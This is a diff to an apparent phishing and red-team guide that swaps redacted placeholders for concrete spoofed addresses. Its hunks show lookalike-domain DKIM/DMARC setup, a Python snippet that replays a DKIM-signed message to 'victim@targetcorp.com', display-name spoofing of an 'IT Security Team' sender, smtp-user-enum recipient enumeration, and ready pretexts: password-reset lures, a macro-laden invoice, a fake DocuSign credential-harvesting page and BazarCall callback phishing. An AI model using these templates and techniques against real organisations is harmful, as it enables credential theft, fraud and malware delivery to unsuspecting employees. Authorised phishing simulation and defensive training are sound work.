@@ -53,7 +53,7 @@ Proper SPF, DKIM, and DMARC records are non-negotiable. Without them, most moder
 opendkim-genkey -s mail -d targetcorp-portal.com -b 2048
 
 # DMARC record -- set policy to none during warmup
-# _dmarc.targetcorp-portal.com TXT "v=DMARC1; p=none; rua=mailto:<EMAIL-REDACTED>"
+# _dmarc.targetcorp-portal.com TXT "v=DMARC1; p=none; rua=mailto:dmarc@targetcorp-portal.com"
 
 # Verify DNS propagation
 dig TXT targetcorp-portal.com
@@ -272,8 +272,8 @@ with open("signed_message.eml", "r") as f:
 with smtplib.SMTP("mail.targetcorp-portal.com", 25) as smtp:
     smtp.starttls()
     smtp.sendmail(
-        "<EMAIL-REDACTED>",   # envelope from
-        "<EMAIL-REDACTED>",          # envelope to
+        "noreply@trusted-service.com",   # envelope from
+        "victim@targetcorp.com",          # envelope to
         msg.as_string()                   # original DKIM-signed content
     )
 ```
@@ -283,7 +283,7 @@ with smtplib.SMTP("mail.targetcorp-portal.com", 25) as smtp:
 The simplest bypass -- set the display name to match a trusted sender. Most email clients show the display name prominently and hide the actual address.
 
 ```text
-From: "IT Security Team <<EMAIL-REDACTED>>" <<EMAIL-REDACTED>>
+From: "IT Security Team <security@targetcorp.com>" <attacker@targetcorp-portal.com>
 Subject: Mandatory Password Reset - Action Required
 
 Combined with a homoglyph domain:
@@ -390,23 +390,23 @@ smtp-user-enum -M RCPT -U emails.txt -t mail.targetcorp.com
 
 ```text
 Scenario: IT department password reset
-  From: IT Helpdesk <<EMAIL-REDACTED>>
+  From: IT Helpdesk <helpdesk@targetcorp-portal.com>
   Pretext: Annual security compliance requires password rotation.
   Urgency: Account lockout in 24 hours.
   Landing: Cloned SSO portal.
 
 Scenario: Vendor invoice
-  From: <EMAIL-REDACTED> (compromised or spoofed)
+  From: accounts@vendor-corp.com (compromised or spoofed)
   Pretext: Updated banking details for upcoming payment.
   Payload: Macro-enabled Excel "invoice."
 
 Scenario: Shared document notification
-  From: DocuSign <<EMAIL-REDACTED>>
+  From: DocuSign <no-reply@docusign-notifications.com>
   Pretext: HR document awaiting signature.
   Landing: Credential harvesting page styled as DocuSign.
 
 Scenario: Callback phishing (BazarCall)
-  From: <EMAIL-REDACTED>
+  From: subscription@streaming-service-portal.com
   Pretext: Subscription renewal charge of $499.99.
   Action: Call this number to cancel (leads to vishing agent).
 ```
